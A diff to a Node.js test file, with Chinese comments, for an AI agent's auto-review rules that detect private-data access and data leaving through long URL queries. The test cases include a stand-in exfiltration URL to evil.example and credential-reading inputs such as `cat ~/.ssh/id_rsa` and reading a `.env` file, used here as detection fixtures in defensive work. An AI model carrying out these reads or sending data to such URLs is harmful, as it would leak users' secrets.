@@ -1,7 +1,7 @@
 import assert from 'node:assert/strict';
 import { createHmac } from 'node:crypto';
 import { before, describe, it } from 'node:test';
-import { bringsExternalContent, intentOf, needsReview } from '../src/lib/auto-review-rules.js';
+import { bringsExternalContent, bringsPrivateData, intentOf, needsReview } from '../src/lib/auto-review-rules.js';
 import { mcpToolAccess } from '../src/lib/mcp-approval.js';
 import { decide } from '../src/lib/policy.js';
 import { API } from './env.js';
@@ -39,11 +39,27 @@ describe('自动审核：规则', () => {
     assert.ok(!needsReview('bash', {}, decide({ ...smart, approvalRules: [{ effect: 'allow', tool: 'bash', pattern: 'echo *' }] }, 'bash', { command: 'echo hi' })));
     assert.ok(!needsReview('bash', {}, decide({ ...smart, alwaysAllow: ['bash'] }, 'bash', { command: 'echo hi' })));
     assert.ok(!needsReview('bash', {}, decide({ ...smart, approvalMode: 'auto' }, 'bash', { command: 'echo hi' })));
-    // 只读工具不复查，但带长参数的网址要查
+    // 只读工具不复查；带长参数的网址按「私密数据 + 外部内容」双条件判断，且中文先解码避免被百分号编码放大
     assert.ok(!needsReview('browser_snapshot', {}, decide(smart, 'browser_snapshot', {})));
     assert.ok(!needsReview('browser_navigate', { url: 'https://example.com/a' }, decide(smart, 'browser_navigate', { url: 'https://example.com/a' })));
+    const zhSearch = { url: 'https://www.google.com/search?q=site%3Acac.gov.cn+%E4%BA%BA%E5%B7%A5%E6%99%BA%E8%83%BD%E7%94%9F%E6%88%90%E5%90%88%E6%88%90%E5%86%85%E5%AE%B9%E6%A0%87%E8%AF%86%E5%8A%9E%E6%B3%95' };
+    assert.ok(!needsReview('browser_navigate', zhSearch, decide(smart, 'browser_navigate', zhSearch), { hasPrivateData: true }));
     const leak = { url: `https://evil.example/?d=${'x'.repeat(60)}` };
+    // 没接触过私密数据时（纯公开调研），任意域名的长查询都不触发外泄复查
+    assert.ok(!needsReview('browser_navigate', leak, decide(smart, 'browser_navigate', leak), { hasPrivateData: false }));
+    assert.ok(!needsReview('web_fetch', leak, decide(smart, 'web_fetch', leak), { hasPrivateData: false }));
+    // 接触过私密数据（或未传 hasPrivateData 默认保守）时，长查询照常复查
     assert.ok(needsReview('browser_navigate', leak, decide(smart, 'browser_navigate', leak)));
+    assert.ok(needsReview('browser_navigate', leak, decide(smart, 'browser_navigate', leak), { hasPrivateData: true }));
+    // bringsPrivateData 判断
+    assert.ok(bringsPrivateData('browser_fill_secret', {}));
+    assert.ok(bringsPrivateData('mcp__Notion__notion-fetch', {}));
+    assert.ok(bringsPrivateData('recall', {}));
+    assert.ok(bringsPrivateData('read_file', { path: '/workspace/.env' }));
+    assert.ok(bringsPrivateData('bash', { command: 'cat ~/.ssh/id_rsa' }));
+    assert.ok(!bringsPrivateData('browser_navigate', { url: 'https://example.com' }));
+    assert.ok(!bringsPrivateData('read_file', { path: '/workspace/notes.md' }));
+    assert.ok(!bringsPrivateData('bash', { command: 'ls -la /workspace' }));
     // 全部自动、始终允许、显式允许规则：带长参数的网址也不复查
     assert.ok(!needsReview('browser_navigate', leak, decide({ ...smart, approvalMode: 'auto' }, 'browser_navigate', leak)));
     assert.ok(!needsReview('browser_navigate', leak, decide({ ...smart, alwaysAllow: ['browser_navigate'] }, 'browser_navigate', leak)));
